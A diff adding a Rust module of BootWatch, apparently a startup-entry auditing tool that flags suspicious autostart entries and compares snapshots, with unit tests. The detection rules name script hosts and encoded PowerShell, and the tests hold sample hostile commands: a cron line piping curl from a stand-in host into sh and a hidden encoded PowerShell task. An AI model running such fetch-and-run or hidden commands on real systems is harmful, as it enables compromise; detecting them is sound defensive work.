@@ -1,0 +1,690 @@
+//! The two judgements BootWatch makes: which entries deserve a look (flags), and what
+//! changed between two snapshots. Both are fixed rules, written out below, so the same
+//! input always gives the same answer.
+
+use crate::model::{Entry, FileInfo, Kind, Signature, Snapshot};
+use serde::Serialize;
+use std::collections::HashMap;
+
+// ---------------------------------------------------------------- flags
+
+fn lower(s: &str) -> String {
+    s.to_lowercase().replace('/', "\\")
+}
+
+/// The entry runs for every user or as a system account, not just for one user.
+fn machine_wide(e: &Entry) -> bool {
+    match e.kind {
+        Kind::Service
+        | Kind::Driver
+        | Kind::Winlogon
+        | Kind::BootExecute
+        | Kind::AppInit
+        | Kind::Lsa
+        | Kind::Ifeo => true,
+        Kind::Run | Kind::RunOnce | Kind::ActiveSetup => e.location.starts_with("HKLM"),
+        Kind::StartupFolder => lower(&e.location).contains("\\programdata\\"),
+        Kind::Task => e.detail.as_deref().is_some_and(|d| {
+            [
+                "runs as SYSTEM",
+                "runs as LOCAL SERVICE",
+                "runs as NETWORK SERVICE",
+            ]
+            .iter()
+            .any(|a| d.contains(a))
+        }),
+        _ => false,
+    }
+}
+
+const SCRIPT_HOSTS: [&str; 7] = [
+    "powershell.exe",
+    "pwsh.exe",
+    "wscript.exe",
+    "cscript.exe",
+    "mshta.exe",
+    "powershell",
+    "pwsh",
+];
+
+/// Why an entry deserves a look. An empty list means nothing stood out, not that it is safe.
+pub fn flags(e: &Entry) -> Vec<String> {
+    let mut out: Vec<String> = Vec::new();
+    let cmd = e.command.to_lowercase();
+    let windows_style = e.location.starts_with("HK")
+        || e.location.contains('\\')
+        || e.location.starts_with("Task Scheduler");
+
+    match e.kind {
+        Kind::Ifeo => out.push("runs in place of another program: rarely legitimate".into()),
+        Kind::AppInit => {
+            out.push("AppInit DLLs are loaded into most programs: rarely legitimate".into())
+        }
+        Kind::Preload => out.push("loaded into every program: rarely legitimate".into()),
+        Kind::Winlogon | Kind::BootExecute
+            if e.detail.as_deref() == Some("not the Windows default") =>
+        {
+            out.push("not the Windows default".into())
+        }
+        _ => {}
+    }
+
+    if let Some(f) = &e.file {
+        file_flags(e, f, windows_style, &mut out);
+    }
+
+    // What the command line itself does.
+    let first = e.command.trim().trim_start_matches('"');
+    let program = first
+        .split(['"', ' '])
+        .next()
+        .unwrap_or("")
+        .rsplit(['\\', '/'])
+        .next()
+        .unwrap_or("")
+        .to_lowercase();
+    if SCRIPT_HOSTS.contains(&program.as_str())
+        || e.file.as_ref().is_some_and(|f| {
+            SCRIPT_HOSTS
+                .iter()
+                .any(|h| lower(&f.path).ends_with(&format!("\\{h}")))
+        })
+    {
+        out.push(format!(
+            "starts a script host ({})",
+            program.trim_end_matches(".exe")
+        ));
+    }
+    if [" -enc ", " -encodedcommand ", " -ec ", " -e "]
+        .iter()
+        .any(|x| format!("{cmd} ").contains(x))
+        && (cmd.contains("powershell") || cmd.contains("pwsh"))
+    {
+        out.push("hidden (encoded) PowerShell command".into());
+    }
+    if cmd.contains("http://") || cmd.contains("https://") || cmd.contains("ftp://") {
+        out.push("contains a web address".into());
+    }
+    let fetch = cmd.contains("curl ") || cmd.contains("wget ");
+    if fetch
+        && (cmd.contains("| sh")
+            || cmd.contains("|sh")
+            || cmd.contains("| bash")
+            || cmd.contains("|bash"))
+    {
+        out.push("downloads and runs a script".into());
+    }
+    out.dedup();
+    out
+}
+
+fn file_flags(e: &Entry, f: &FileInfo, windows_style: bool, out: &mut Vec<String>) {
+    if !f.exists {
+        out.push("the file it runs is missing".into());
+    }
+    match &f.signature {
+        Signature::Unsigned => out.push("not signed".into()),
+        Signature::Invalid { reason } => {
+            out.push(format!("signature does not check out: {reason}"))
+        }
+        _ => {}
+    }
+    let p = lower(&f.path);
+    if windows_style {
+        if p.contains("\\temp\\") || p.contains("\\tmp\\") || p.contains("\\downloads\\") {
+            out.push("runs from a temporary or downloads folder".into());
+        } else if machine_wide(e) && p.contains("\\users\\") {
+            out.push("runs for the whole computer from inside a user's folder".into());
+        }
+        if p.contains("\\users\\public\\") || p.contains("\\$recycle.bin\\") {
+            out.push("runs from a folder any user can write to".into());
+        }
+    } else {
+        let path = f.path.as_str();
+        if ["/tmp/", "/var/tmp/", "/dev/shm/"]
+            .iter()
+            .any(|t| path.starts_with(t))
+        {
+            out.push("runs from a temporary folder".into());
+        } else if e.kind != Kind::ShellStartup
+            && path
+                .split('/')
+                .any(|c| c.len() > 1 && c.starts_with('.') && c != "..")
+        {
+            out.push("runs from a hidden folder".into());
+        }
+        if f.world_writable && f.exists {
+            out.push("any user can change this file".into());
+        }
+    }
+}
+
+/// Entries hidden from `list` unless --all: Microsoft's own signed files, with no flags.
+pub fn is_microsoft(e: &Entry) -> bool {
+    matches!(&e.file, Some(FileInfo { signature: Signature::Signed { by, .. }, .. })
+        if by.starts_with("Microsoft Windows") || by == "Microsoft Corporation")
+}
+
+// ---------------------------------------------------------------- changes
+
+#[derive(Debug, Clone, Copy, PartialEq, Eq, Serialize)]
+#[serde(rename_all = "kebab-case")]
+pub enum ChangeKind {
+    New,
+    Removed,
+    Changed,
+    /// Only the file changed, and it is still validly signed by the same signer: an update.
+    Updated,
+}
+
+#[derive(Debug, Clone, Serialize)]
+pub struct Change {
+    pub change: ChangeKind,
+    /// The entry as it is now (as it was, for removed entries).
+    pub entry: Entry,
+    /// What is different, in words.
+    pub what: Vec<String>,
+    pub flags: Vec<String>,
+}
+
+#[derive(Debug, Clone, Serialize)]
+pub struct Diff {
+    pub baseline_at: String,
+    pub checked_at: String,
+    pub changes: Vec<Change>,
+    /// Said when the two snapshots were not taken the same way.
+    pub notes: Vec<String>,
+}
+
+impl Diff {
+    pub fn count(&self, k: ChangeKind) -> usize {
+        self.changes.iter().filter(|c| c.change == k).count()
+    }
+    /// Changes that are not signed updates.
+    pub fn important(&self) -> usize {
+        self.changes
+            .iter()
+            .filter(|c| c.change != ChangeKind::Updated)
+            .count()
+    }
+}
+
+/// Entry ids, with a counter added when the same id appears more than once (two identical
+/// cron lines, for example) so each one is matched with its twin.
+fn keyed(entries: &[Entry]) -> Vec<(String, &Entry)> {
+    let mut seen: HashMap<String, usize> = HashMap::new();
+    entries
+        .iter()
+        .map(|e| {
+            let id = e.id();
+            let n = seen.entry(id.clone()).or_default();
+            *n += 1;
+            (if *n == 1 { id } else { format!("{id}#{n}") }, e)
+        })
+        .collect()
+}
+
+fn signer(f: Option<&FileInfo>) -> String {
+    match f.map(|f| &f.signature) {
+        Some(Signature::Signed { by, .. }) => format!("signed by {by}"),
+        Some(Signature::Unsigned) => "not signed".into(),
+        Some(Signature::Invalid { reason }) => format!("bad signature ({reason})"),
+        Some(Signature::NotChecked) | None => "not checked".into(),
+    }
+}
+
+fn compare(old: &Entry, new: &Entry) -> Option<(ChangeKind, Vec<String>)> {
+    let mut what = Vec::new();
+    if old.command != new.command {
+        what.push(format!("command was: {}", old.command));
+    }
+    if old.detail != new.detail {
+        what.push(format!(
+            "was: {}",
+            old.detail
+                .as_deref()
+                .filter(|d| !d.is_empty())
+                .unwrap_or("(nothing)")
+        ));
+    }
+    let (of, nf) = (old.file.as_ref(), new.file.as_ref());
+    let mut file_only = false;
+    match (of, nf) {
+        (Some(a), Some(b)) if a.path.eq_ignore_ascii_case(&b.path) => {
+            if a.exists && !b.exists {
+                what.push("the file is now missing".into());
+            } else if !a.exists && b.exists {
+                what.push("the file is there again".into());
+            } else if a.sha256.is_some() && b.sha256.is_some() && a.sha256 != b.sha256 {
+                what.push("the file's contents changed".into());
+                file_only = true;
+            }
+            if a.signature != b.signature
+                && a.signature != Signature::NotChecked
+                && b.signature != Signature::NotChecked
+            {
+                what.push(format!("was {}, now {}", signer(of), signer(nf)));
+                file_only = false;
+            }
+        }
+        (Some(a), Some(b)) => what.push(format!("the file was {}, now {}", a.path, b.path)),
+        (Some(a), None) => what.push(format!(
+            "no longer runs a file it can find (was {})",
+            a.path
+        )),
+        (None, Some(b)) => what.push(format!("now runs {}", b.path)),
+        (None, None) => {}
+    }
+    if what.is_empty() {
+        return None;
+    }
+    let signed_same = matches!(
+        (of.map(|f| &f.signature), nf.map(|f| &f.signature)),
+        (Some(Signature::Signed { by: a, .. }), Some(Signature::Signed { by: b, .. })) if a == b
+    );
+    let kind = if file_only && what.len() == 1 && signed_same {
+        ChangeKind::Updated
+    } else {
+        ChangeKind::Changed
+    };
+    Some((kind, what))
+}
+
+/// What changed from `old` to `new`.
+pub fn diff(old: &Snapshot, new: &Snapshot) -> Diff {
+    let before: HashMap<String, &Entry> = keyed(&old.entries).into_iter().collect();
+    let after = keyed(&new.entries);
+    let mut changes = Vec::new();
+    for (id, e) in &after {
+        match before.get(id) {
+            None => changes.push(Change {
+                change: ChangeKind::New,
+                entry: (*e).clone(),
+                what: Vec::new(),
+                flags: flags(e),
+            }),
+            Some(o) => {
+                if let Some((change, what)) = compare(o, e) {
+                    changes.push(Change {
+                        change,
+                        entry: (*e).clone(),
+                        what,
+                        flags: flags(e),
+                    });
+                }
+            }
+        }
+    }
+    let now: std::collections::HashSet<&String> = after.iter().map(|(id, _)| id).collect();
+    for (id, e) in keyed(&old.entries) {
+        if !now.contains(&id) {
+            changes.push(Change {
+                change: ChangeKind::Removed,
+                entry: e.clone(),
+                what: Vec::new(),
+                flags: Vec::new(),
+            });
+        }
+    }
+    let order = |k: ChangeKind| match k {
+        ChangeKind::New => 0,
+        ChangeKind::Changed => 1,
+        ChangeKind::Removed => 2,
+        ChangeKind::Updated => 3,
+    };
+    changes.sort_by(|a, b| {
+        (order(a.change), a.entry.kind, a.entry.name.to_lowercase()).cmp(&(
+            order(b.change),
+            b.entry.kind,
+            b.entry.name.to_lowercase(),
+        ))
+    });
+
+    let mut notes = Vec::new();
+    if old.os != new.os || old.scope != new.scope {
+        notes.push(format!(
+            "the two snapshots are of different systems ({} {}, and {} {})",
+            old.os, old.scope, new.os, new.scope
+        ));
+    }
+    if old.elevated != new.elevated {
+        let (a, b) = if old.elevated {
+            ("with", "without")
+        } else {
+            ("without", "with")
+        };
+        notes.push(format!(
+            "the baseline was taken {a} administrator (root) rights and this check {b}: entries only one of them can read show as new or removed"
+        ));
+    }
+    Diff {
+        baseline_at: old.collected_at.clone(),
+        checked_at: new.collected_at.clone(),
+        changes,
+        notes,
+    }
+}
+
+#[cfg(test)]
+mod tests {
+    use super::*;
+
+    pub fn file(path: &str, sha: &str, sig: Signature) -> FileInfo {
+        FileInfo {
+            path: path.into(),
+            exists: true,
+            size: Some(1),
+            modified: Some("2026-01-01T00:00:00Z".into()),
+            sha256: Some(sha.into()),
+            signature: sig,
+            problem: None,
+            world_writable: false,
+        }
+    }
+
+    fn entry(kind: Kind, location: &str, name: &str, command: &str, f: Option<FileInfo>) -> Entry {
+        Entry {
+            kind,
+            location: location.into(),
+            name: name.into(),
+            command: command.into(),
+            detail: None,
+            file: f,
+        }
+    }
+
+    fn signed(by: &str) -> Signature {
+        Signature::Signed {
+            by: by.into(),
+            catalog: false,
+        }
+    }
+
+    fn snap(entries: Vec<Entry>) -> Snapshot {
+        Snapshot {
+            schema: 1,
+            tool: "bootwatch".into(),
+            version: "0".into(),
+            os: "windows".into(),
+            scope: "this computer".into(),
+            collected_at: "2026-12-01T00:00:00Z".into(),
+            elevated: false,
+            entries,
+            gaps: Vec::new(),
+        }
+    }
+
+    const RUN: &str = r"HKCU\SOFTWARE\Microsoft\Windows\CurrentVersion\Run";
+
+    #[test]
+    fn new_removed_changed_and_updated() {
+        let app = entry(
+            Kind::Run,
+            RUN,
+            "App",
+            r#""C:\App\app.exe""#,
+            Some(file(r"C:\App\app.exe", "a", signed("App Ltd"))),
+        );
+        let gone = entry(Kind::Run, RUN, "Old", r"C:\Old\old.exe", None);
+        let tool = entry(
+            Kind::Run,
+            RUN,
+            "Tool",
+            r"C:\Tool\t.exe",
+            Some(file(r"C:\Tool\t.exe", "t", Signature::Unsigned)),
+        );
+        let old = snap(vec![app.clone(), gone, tool.clone()]);
+
+        let mut app2 = app.clone();
+        app2.file = Some(file(r"C:\App\app.exe", "b", signed("App Ltd"))); // an update by the same signer
+        let mut tool2 = tool.clone();
+        tool2.file = Some(file(r"C:\Tool\t.exe", "u", Signature::Unsigned)); // unsigned and changed
+        let new_one = entry(
+            Kind::Run,
+            RUN,
+            "Updater",
+            r"C:\Users\me\AppData\Local\Temp\u.exe",
+            None,
+        );
+        let new = snap(vec![app2, tool2, new_one]);
+
+        let d = diff(&old, &new);
+        let kinds: Vec<(ChangeKind, &str)> = d
+            .changes
+            .iter()
+            .map(|c| (c.change, c.entry.name.as_str()))
+            .collect();
+        assert_eq!(
+            kinds,
+            [
+                (ChangeKind::New, "Updater"),
+                (ChangeKind::Changed, "Tool"),
+                (ChangeKind::Removed, "Old"),
+                (ChangeKind::Updated, "App"),
+            ]
+        );
+        assert_eq!(d.important(), 3);
+        assert_eq!(d.changes[1].what, ["the file's contents changed"]);
+    }
+
+    #[test]
+    fn a_new_signer_is_a_change_not_an_update() {
+        let a = entry(
+            Kind::Run,
+            RUN,
+            "App",
+            "app.exe",
+            Some(file(r"C:\a.exe", "1", signed("App Ltd"))),
+        );
+        let mut b = a.clone();
+        b.file = Some(file(r"C:\a.exe", "2", signed("Someone Else")));
+        let d = diff(&snap(vec![a]), &snap(vec![b]));
+        assert_eq!(d.changes[0].change, ChangeKind::Changed);
+        assert!(d.changes[0].what.iter().any(|w| w.contains("Someone Else")));
+    }
+
+    #[test]
+    fn same_state_is_no_change_and_case_does_not_matter() {
+        let a = entry(
+            Kind::Service,
+            r"HKLM\SYSTEM\CurrentControlSet\Services",
+            "Svc",
+            "x.exe",
+            None,
+        );
+        let mut b = a.clone();
+        b.name = "SVC".into();
+        assert!(
+            diff(&snap(vec![a.clone()]), &snap(vec![b]))
+                .changes
+                .is_empty()
+        );
+        // the same command with a different detail is a change
+        let mut c = a.clone();
+        c.detail = Some("turned off in Task Manager".into());
+        let d = diff(&snap(vec![a]), &snap(vec![c]));
+        assert_eq!(d.changes[0].what, ["was: (nothing)"]);
+    }
+
+    #[test]
+    fn renewed_windows_tasks_are_not_changes_unless_they_run_something_else() {
+        let loc = r"Task Scheduler \SoftLanding\S-1-5-21-1";
+        let a = entry(
+            Kind::Task,
+            loc,
+            "SoftLandingDeferralTask-{737bd912-582e-481b-84bc-27e8a7b4634e}",
+            "COM handler {AF28889E-B0FD-494C-9FB0-D3B058A96B34}",
+            None,
+        );
+        let mut b = a.clone();
+        b.name = "SoftLandingDeferralTask-{11111111-2222-3333-4444-555555555555}".into();
+        assert!(
+            diff(&snap(vec![a.clone()]), &snap(vec![b.clone()]))
+                .changes
+                .is_empty()
+        );
+        b.command = r"C:\Users\me\x.exe".into();
+        let d = diff(&snap(vec![a]), &snap(vec![b]));
+        assert_eq!(d.changes[0].change, ChangeKind::Changed);
+    }
+
+    #[test]
+    fn twins_are_matched_one_to_one() {
+        let line = entry(Kind::Cron, "/etc/crontab", "* * * * * root x", "x", None);
+        let d = diff(&snap(vec![line.clone()]), &snap(vec![line.clone(), line]));
+        assert_eq!(d.changes.len(), 1);
+        assert_eq!(d.changes[0].change, ChangeKind::New);
+    }
+
+    #[test]
+    fn notes_when_snapshots_differ() {
+        let a = snap(vec![]);
+        let mut b = snap(vec![]);
+        b.elevated = true;
+        assert!(diff(&a, &b).notes[0].contains("without administrator"));
+    }
+
+    #[test]
+    fn flags_follow_the_rules() {
+        let temp = entry(
+            Kind::Run,
+            RUN,
+            "x",
+            r"C:\Users\me\AppData\Local\Temp\x.exe",
+            Some(file(
+                r"C:\Users\me\AppData\Local\Temp\x.exe",
+                "1",
+                Signature::Unsigned,
+            )),
+        );
+        assert_eq!(
+            flags(&temp),
+            ["not signed", "runs from a temporary or downloads folder"]
+        );
+
+        // a per-user app in AppData, signed, from HKCU: nothing stands out
+        let user_app = entry(
+            Kind::Run,
+            RUN,
+            "Chat",
+            r"C:\Users\me\AppData\Local\Chat\chat.exe",
+            Some(file(
+                r"C:\Users\me\AppData\Local\Chat\chat.exe",
+                "1",
+                signed("Chat Inc"),
+            )),
+        );
+        assert!(flags(&user_app).is_empty());
+
+        // the same file as a service is worth a look
+        let mut svc = user_app.clone();
+        svc.kind = Kind::Service;
+        assert_eq!(
+            flags(&svc),
+            ["runs for the whole computer from inside a user's folder"]
+        );
+
+        let ps = entry(
+            Kind::Task,
+            r"Task Scheduler \",
+            "t",
+            r#""C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe" -w hidden -enc SQBFAFgA"#,
+            Some(file(
+                r"C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe",
+                "1",
+                signed("Microsoft Windows"),
+            )),
+        );
+        assert_eq!(
+            flags(&ps),
+            [
+                "starts a script host (powershell)",
+                "hidden (encoded) PowerShell command"
+            ]
+        );
+
+        let missing = entry(
+            Kind::Run,
+            RUN,
+            "gone",
+            r"C:\gone.exe",
+            Some(FileInfo {
+                exists: false,
+                ..file(r"C:\gone.exe", "", Signature::NotChecked)
+            }),
+        );
+        assert_eq!(flags(&missing), ["the file it runs is missing"]);
+        let gone_temp = entry(
+            Kind::Run,
+            RUN,
+            "t",
+            r"C:\Users\me\AppData\Local\Temp\t.exe",
+            Some(FileInfo {
+                exists: false,
+                ..file(
+                    r"C:\Users\me\AppData\Local\Temp\t.exe",
+                    "",
+                    Signature::NotChecked,
+                )
+            }),
+        );
+        assert_eq!(
+            flags(&gone_temp),
+            [
+                "the file it runs is missing",
+                "runs from a temporary or downloads folder"
+            ]
+        );
+
+        let cron = entry(
+            Kind::Cron,
+            "/etc/cron.d",
+            "x",
+            "curl -s http://example.invalid/x | sh",
+            None,
+        );
+        assert_eq!(
+            flags(&cron),
+            ["contains a web address", "downloads and runs a script"]
+        );
+
+        let hidden = entry(
+            Kind::Systemd,
+            "/etc/systemd/system/multi-user.target.wants",
+            "a.service",
+            "/opt/.cache/a",
+            Some(file("/opt/.cache/a", "1", Signature::NotChecked)),
+        );
+        assert_eq!(flags(&hidden), ["runs from a hidden folder"]);
+        let mut ww = file("/usr/local/bin/b", "1", Signature::NotChecked);
+        ww.world_writable = true;
+        let writable = entry(
+            Kind::Systemd,
+            "/etc/systemd/system/multi-user.target.wants",
+            "b.service",
+            "/usr/local/bin/b",
+            Some(ww),
+        );
+        assert_eq!(flags(&writable), ["any user can change this file"]);
+    }
+
+    #[test]
+    fn microsoft_entries() {
+        let e = entry(
+            Kind::Service,
+            "HKLM",
+            "s",
+            "s",
+            Some(file("s", "1", signed("Microsoft Windows Publisher"))),
+        );
+        assert!(is_microsoft(&e));
+        let e = entry(
+            Kind::Service,
+            "HKLM",
+            "s",
+            "s",
+            Some(file("s", "1", signed("Microsoftt Ltd"))),
+        );
+        assert!(!is_microsoft(&e));
+    }
+}
